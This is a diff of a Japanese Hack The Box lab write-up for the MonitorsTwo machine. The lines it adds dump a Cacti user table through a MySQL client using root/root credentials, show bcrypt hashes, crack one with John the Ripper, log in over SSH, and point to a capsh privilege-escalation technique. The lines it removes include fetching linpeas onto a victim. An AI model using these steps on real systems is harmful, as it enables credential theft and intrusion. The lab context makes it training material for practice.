@@ -1,24 +1,6 @@
 # Machine - MonitorsTwo
 
-　Step0：
 
-　　ターゲットドメインの確定->paper.htb
-
-　Step1：
-
-　　サブドメインの列挙 -> office.paper, chat.office.paper
-　　
-　Step2：
-
-　　エンドポイントの抽出
-
-　Step3：
-
-　　パラメータの抽出
-
-　Step4：
-
-　　スキャンの開始
 　　
 ## port scan
 
@@ -155,7 +137,104 @@ fi
 exec "$@"
 ```
 
+mysqlを叩けるみたいだ。
 
+https://linuxize.com/post/show-tables-in-mysql-database/ 
+show tables;でテーブル一覧を取得してみる。
+user_auth というテーブルがあるみたい。
+```victim
+bash-5.1$ mysql --host=db --user=root --password=root cacti -e "show tables;"
+...
+user_auth
+user_auth_cache
+user_auth_group
+user_auth_group_members
+user_auth_group_perms
+user_auth_group_realm
+user_auth_perms
+user_auth_realm
+user_domains
+user_domains_ldap
+user_log
+vdef
+vdef_items
+version
+```
+
+出力結果が崩れているが、3ユーザーのデータが見つかった。
+
+admin "$2y$10$IhEA.Og8vrvwueM7VEDkUes3pwc3zaBbQ/iuqMft/llx8utpR1hjC"
+guest "43e9a4ab75570f5b"
+marcus "$2y$10$vcrYth5YcCLlZaPDj6PwqOYTw68W1.3WeKlBn70JonsdW/MhFYK4C"
+
+```victim
+bash-5.1$ mysql --host=db --user=root --password=root cacti -e "select * from user_auth;"
+
+<--password=root cacti -e "select * from user_auth;"
+id      username        password        realm   full_name       email_address   must_change_password   password_change  show_tree       show_list       show_preview    graph_settings  login_opts      policy_graphs   policy_trees    policy_hosts    policy_graph_templates  enabled lastchange      lastlogin      password_history locked  failed_attempts lastfail        reset_perms
+1       admin   $2y$10$IhEA.Og8vrvwueM7VEDkUes3pwc3zaBbQ/iuqMft/llx8utpR1hjC    0       Jamie Thompson admin@monitorstwo.htb            on      on      on      on      on      2       1       1       1      1on      -1      -1      -1              0       0       663348655
+3       guest   43e9a4ab75570f5b        0       Guest Account           on      on      on      on     on       3       1       1       1       1       1               -1      -1      -1              0      00
+4       marcus  $2y$10$vcrYth5YcCLlZaPDj6PwqOYTw68W1.3WeKlBn70JonsdW/MhFYK4C    0       Marcus Brune   marcus@monitorstwo.htb                   on      on      on      on      1       1       1       1      1on      -1      -1              on      0       0       2135691668
+bash-5.1$ 
+```
+
+パスワードハッシュを解読するため、john the ripperをつかう。
+ChatGPTにこのハッシュについて聞いてみると、先頭文字列はbcrypt algorithmであることを示しているとのこと。
+> `$2y$`: This indicates that the hash is using the bcrypt algorithm with the "$2y$" version
+
+rockyouのキーワードリストで、funkymonkeyがパスワードであることがわかった。
+
+```local
+┌──(kali㉿kali)-[~/htb/MonitorsTwo]
+└─$ cat marcus_pass_hash.txt 
+$2y$10$vcrYth5YcCLlZaPDj6PwqOYTw68W1.3WeKlBn70JonsdW/MhFYK4C
+
+┌──(kali㉿kali)-[~/htb/MonitorsTwo]
+└─$ john marcus_pass_hash.txt --wordlist=~/SecLists/Passwords/Leaked-Databases/rockyou-75.txt --format=bcrypt
+
+funkymonkey      (?)
+```
+
+SSHでmarcusにアクセスできた。
+
+```local
+┌──(kali㉿kali)-[~/htb/MonitorsTwo]
+└─$ ssh monitorstwo.htb -l marcus 
+Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.4.0-147-generic x86_64)
+...
+You have mail.
+Last login: Fri Aug 11 23:45:41 2023 from 10.10.14.8
+
+marcus@monitorstwo:~$ cat user.txt
+```
+
+メールがあるみたい。
+このシステムの脆弱性に関するメールみたいだ。
+
+CVE-2021-41091は、DockerのMobyというソフトの脆弱性で、権限が無くてもディレクトリの閲覧や実行ができるようだ。
+
+```victim
+marcus@monitorstwo:~$ cat /var/mail/marcus 
+...
+CVE-2021-33033: This vulnerability affects the Linux kernel before 5.11.14 and is related to the CIPSO 
+and CALIPSO refcounting for the DOI definitions. Attackers can exploit this use-after-free issue to wri
+te arbitrary values. Please update your kernel to version 5.11.14 or later to address this vulnerabilit
+y.
+
+CVE-2020-25706: This cross-site scripting (XSS) vulnerability affects Cacti 1.2.13 and occurs due to im
+proper escaping of error messages during template import previews in the xml_path field. This could all
+ow an attacker to inject malicious code into the webpage, potentially resulting in the theft of sensiti
+ve data or session hijacking. Please upgrade to Cacti version 1.2.14 or later to address this vulnerabi
+lity.
+
+CVE-2021-41091: This vulnerability affects Moby, an open-source project created by Docker for software 
+containerization. Attackers could exploit this vulnerability by traversing directory contents and execu
+ting programs on the data directory with insufficiently restricted permissions. The bug has been fixed 
+in Moby (Docker Engine) version 20.10.9, and users should update to this version as soon as possible. P
+lease note that running containers should be stopped and restarted for the permissions to be fixed.
+...
+
+```
 
 ## 管理者権限を取得
 
@@ -163,37 +242,16 @@ exec "$@"
 
 権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
 
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
+capshが強調表示されている。capshをChatGPTに聞いてみる
 
-```
-kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
-
-kali $ python3 -m http.server 8000
-
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
-
-```
-
-```
-# Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
-less -r /dev/shm/linpeas.txt #Read with colors
-```
-
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
-
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
-
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
+![[./assets/Pasted image 20230812091135.png]]
 
 
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+### capshの権限昇格
+[GTFOBins](https://gtfobins.github.io/)を見ると、[capshについてのページ](https://gtfobins.github.io/gtfobins/capsh/)があった。
+
+[HackTricks Linux Capabilities](https://book.hacktricks.xyz/linux-hardening/privilege-escalation/linux-capabilities) にも詳細な情報が色々書いている。
+
 
 ### bashのセットUIDビット
 
